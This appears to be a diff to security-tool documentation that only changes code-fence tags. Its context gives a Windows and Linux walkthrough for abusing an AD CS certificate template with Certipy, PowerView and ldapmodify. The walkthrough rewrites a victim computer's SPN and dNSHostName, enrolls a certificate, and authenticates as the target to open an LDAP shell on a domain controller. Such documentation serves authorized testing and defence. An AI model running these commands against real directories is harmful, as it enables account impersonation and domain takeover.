@@ -25,7 +25,7 @@ Step 1: Remove SPNs including `dNSHostName` on victim.
 
 Set SPN of the victim computer using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'serviceprincipalname'='HOST/victim'}
 ```
 
@@ -33,7 +33,7 @@ Step 2: Create .exe version of Certipy.
 
 Install PyInstaller on a host with python installed, clone down Certipy from GitHub, and run this cmdlet from the root of the GitHub repo to bundle the python project into an .exe binary which can be used on Windows computer where Python is not installed:
 
-```bash
+```bash inline
 pyinstaller ./Certipy.spec
 ```
 
@@ -43,7 +43,7 @@ Step 3: Set `dNSHostName` of victim computer to targeted computer's `dNSHostName
 
 Set `dNSHostName` of the victim principal using Certipy:
 
-```bash
+```bash inline
 Certipy.exe account update -u ATTACKER@CORP.LOCAL -p PWD -user VICTIM$ -dns TARGET.CORP.LOCAL
 ```
 
@@ -53,14 +53,14 @@ Step 4: Check if the `mail` attribute of victim must be set and set it if requir
 
 Check if the victim has the `mail` attribute set using PowerView:
 
-```PowerShell
+```PowerShell inline
 Get-DomainObject -Identity VICTIM -Properties mail
 ```
 If the victim has the `mail` attribute set, continue to Step 5.
 
 If the victim does not has the `mail` attribute set, set it to a dummy mail using PowerView:
 
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'mail'='dummy@mail.com'}
 ```
 Step 5: Obtain a session as victim.  There are several options for this step.
@@ -71,7 +71,7 @@ Step 6: Enroll certificate as victim.
 
 Use Certipy as the victim principal to request enrollment in the affected template, specifying the affected [EnterpriseCA](/resources/nodes/enterprise-ca):
 
-```bash
+```bash inline
 Certipy.exe req -u VICTIM$ -p PWD -ca CA-NAME -target CA-SERVER -template TEMPLATE
 ```
 
@@ -81,10 +81,10 @@ Step 7 (Optional): Set `dNSHostName` and SPN of victim to the previous value.
 
 To avoid issues in the environment, set the `dNSHostName` and SPN of the victim computer back to it's previous values using Certipy and PowerView:
 
-```bash
+```bash inline
 Certipy.exe account update -u ATTACKER@CORP.LOCAL -p PWD -user VICTIM$ -dns VICTIM.CORP.LOCAL
 ```
-```PowerShell
+```PowerShell inline
 Set-DomainObject -Identity VICTIM -Set @{'serviceprincipalname'='HOST/victim'}
 ```
 
@@ -92,7 +92,7 @@ Step 8: Perform Schannel authentication as targeted principal against affected D
 
 Open an LDAP shell as the victim using Certipy by specifying the certificate created in Step 6 and the IP of an affected DC:
 
-```bash
+```bash inline
 Certipy.exe auth -pfx TARGET.pfx -dc-ip IP -ldap-shell
 ```
 **Linux**
@@ -103,7 +103,7 @@ Step 1: Remove SPNs including `dNSHostName` on victim.
 
 Remove SPN entries with ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\ndelete: servicePrincipalName\nservicePrincipalName: SPN" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -111,7 +111,7 @@ Step 2: Set `dNSHostName` of victim computer to targeted computer's `dNSHostName
 
 Set `dNSHostName` of the victim principal using Certipy:
 
-```bash
+```bash inline
 certipy account update -username ATTACKER@CORP.LOCAL -password PWD -user VICTIM$ -dns TARGET.CORP.LOCAL
 ```
 
@@ -121,7 +121,7 @@ Step 3: Check if the `mail` attribute of victim must be set and set it if requir
 
 Check if the victim has the `mail` attribute set using ldapsearch:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "VICTIM-DN" mail
 ```
 
@@ -129,7 +129,7 @@ If the victim has the `mail` attribute set, continue to Step 4.
 
 If the victim does not has the `mail` attribute set, set it to a dummy mail using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\nreplace: mail\nmail: test@mail.com" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -141,7 +141,7 @@ Step 5: Enroll certificate as victim.
 
 Use Certipy as the victim principal to request enrollment in the affected template, specifying the affected [EnterpriseCA](/resources/nodes/enterprise-ca):
 
-```bash
+```bash inline
 certipy req -u VICTIM@CORP.LOCAL -p PWD -ca CA-NAME -target CA-SERVER -template TEMPLATE
 ```
 
@@ -151,10 +151,10 @@ Step 6 (Optional): Set `dNSHostName` and SPN of victim to the previous value.
 
 To avoid issues in the environment, set the `dNSHostName` and SPN of the victim computer back to it's previous value using Certipy and ldapmodify:
 
-```bash
+```bash inline
 certipy account update -username ATTACKER@CORP.LOCAL -password PWD -user VICTIM -dns VICTIM.CORP.LOCAL
 ```
-```bash
+```bash inline
 echo -e "dn: VICTIM-DN\nchangetype: modify\nadd: servicePrincipalName\nservicePrincipalName: SPN" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -162,7 +162,7 @@ Step 7: Perform Schannel authentication as targeted principal against affected D
 
 Open an LDAP shell as the victim using Certipy by specifying the certificate created in Step 5 and the IP of an affected DC:
 
-```bash
+```bash inline
 certipy auth -pfx TARGET.pfx -dc-ip IP -ldap-shell
 ```
 
